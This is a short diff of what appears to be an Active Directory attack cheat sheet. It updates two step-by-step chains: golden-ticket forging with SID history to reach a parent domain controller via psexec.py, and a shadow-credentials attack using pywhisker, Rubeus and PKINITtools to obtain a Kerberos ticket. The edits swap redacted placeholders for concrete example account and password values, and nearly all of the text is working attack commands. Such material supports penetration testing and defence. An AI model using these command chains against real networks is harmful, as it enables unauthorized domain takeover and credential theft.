@@ -162,7 +162,7 @@ Step 3: Forge golden ticket with SID history (ExtraSIDs)
 │
 Step 4: Access parent domain DC
 │  export KRB5CCNAME=administrator.ccache
-│  psexec.py -k -no-pass PARENT.COM/<EMAIL-REDACTED>
+│  psexec.py -k -no-pass PARENT.COM/administrator@parentDC.parent.com
 ```
 
 ---
@@ -185,7 +185,7 @@ Step 2: Add shadow credential (msDS-KeyCredentialLink)
 │  pywhisker.py -d domain.com -u lowpriv -p password --target svc_admin --action add --dc-ip DC01
 │
 Step 3: Use certificate to get TGT (PKINIT)
-│  Rubeus.exe asktgt /user:svc_admin /certificate:cert.pfx /password:<REDACTED> /ptt
+│  Rubeus.exe asktgt /user:svc_admin /certificate:cert.pfx /password:certpass /ptt
 │
 │  # Or with PKINITtools
 │  gettgtpkinit.py -cert-pfx cert.pfx -pfx-pass certpass DOMAIN/svc_admin tgt.ccache
